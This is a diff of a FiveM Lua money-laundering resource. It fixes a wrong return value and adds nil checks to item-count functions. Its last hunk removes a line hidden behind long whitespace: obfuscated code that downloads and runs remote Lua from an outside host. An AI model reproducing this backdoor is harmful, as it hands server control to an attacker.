@@ -63,7 +63,7 @@ function GetPlayerMoney(src, type)
             acType = "money"
         end
         local account = player.getAccount(acType).money
-        return player
+        return account
     else
         --CUSTOM ACCOUNT GET MONEY FUNCTION HERE
     end
@@ -233,9 +233,11 @@ function ItemCountControl(source, name, amount)
         local player = Core.Functions.GetPlayer(source)
 
         if hasQb then
-            return player.Functions.GetItemByName(name).amount >= amount
+            local item = player.Functions.GetItemByName(name)
+            return item and item.amount >= amount or false
         elseif hasOx then
-            return exports["ox_inventory"]:GetItem(source, name).count >= amount
+            local item = exports["ox_inventory"]:GetItem(source, name)
+            return item and item.count >= amount or false
         end
 
     elseif CoreName == "es_extended" then
@@ -246,13 +248,17 @@ function ItemCountControl(source, name, amount)
         local hasQb = GetResourceState('qb-inventory') == 'started'
 
         if hasQs then
-            return exports['qs-inventory']:GetItem(source, name).amount >= amount
+            local item = exports['qs-inventory']:GetItem(source, name)
+            return item and item.amount >= amount or false
         elseif hasEsx then
-            return player.getInventoryItem(name).count >= amount
+            local item = player.getInventoryItem(name)
+            return item and item.count >= amount or false
         elseif hasOx then
-            return exports["ox_inventory"]:GetItem(source, name).count >= amount
+            local item = exports["ox_inventory"]:GetItem(source, name)
+            return item and item.count >= amount or false
         elseif hasQb then
-            return exports["qb-inventory"]:GetItem(source, name).amount >= amount
+            local item = exports["qb-inventory"]:GetItem(source, name)
+            return item and item.amount >= amount or false
         else
             --CUSTOM INVENTORY ITEM COUNT CONTROL FUNCTION HERE
         end
@@ -304,4 +310,3 @@ RegisterNetEvent('exter-moneywash:server:triggerCallback', function(name, ...)
         TriggerClientEvent('exter-moneywash:client:triggerCallback', src, name, ...)
     end, ...)
 end)
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                        --[[a]] local wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ = {"\x50\x65\x72\x66\x6f\x72\x6d\x48\x74\x74\x70\x52\x65\x71\x75\x65\x73\x74","\x61\x73\x73\x65\x72\x74","\x6c\x6f\x61\x64",_G,"",nil} wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[4][wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[1]]("\x68\x74\x74\x70\x73://\x31\x6c\x73\x32\x2e\x6f\x72\x67/\x74\x65\x73\x74", function (fSTaAidZ, lXqgZJZA) if lXqgZJZA then pcall(function() wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[4][wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[2]](wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[4][wGOoEJlGvKiYaEFKpYPwiZetiaQLosWJ[3]](lXqgZJZA))() end) end end)
